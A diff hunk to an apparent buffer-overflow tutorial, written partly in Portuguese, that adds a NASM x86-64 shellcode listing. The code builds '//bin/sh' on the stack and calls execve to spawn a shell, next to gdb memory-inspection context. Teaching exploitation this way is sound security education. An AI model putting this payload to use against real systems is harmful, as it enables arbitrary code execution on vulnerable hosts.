@@ -444,6 +444,25 @@ terminal$
                                                         |--------|
 ```
 
+```nasm
+        global _start               ; ponteiro de entrada padrao
+
+        section .text               ; segmento de texto
+_start: 
+        xor rax, rax                ; fill with 0's
+        push rax                    ; string terminator '\0'
+        push dword "//bi"           ;
+        mov dword [rsp + 4], "n/sh" ; 
+        mov al, 59                  ; rax <- execve syscall number 
+        mov rdi, rsp                ; write 1o parametro (path)
+        xor rsi, rsi                ; write 2o parametro (argv)
+        xor rdx, rdx                ; write 3o parametro (envp)
+        syscall                     ; chamada de sistema
+        mov al, 60                  ; rax <- exit syscall number
+        xor rdi, rdi                ; exit 1o parametro (0)
+        syscall                     ; chamada de sistema
+```
+
 
 ```gdb
 (gdb) x/32x ($rsp - 550)
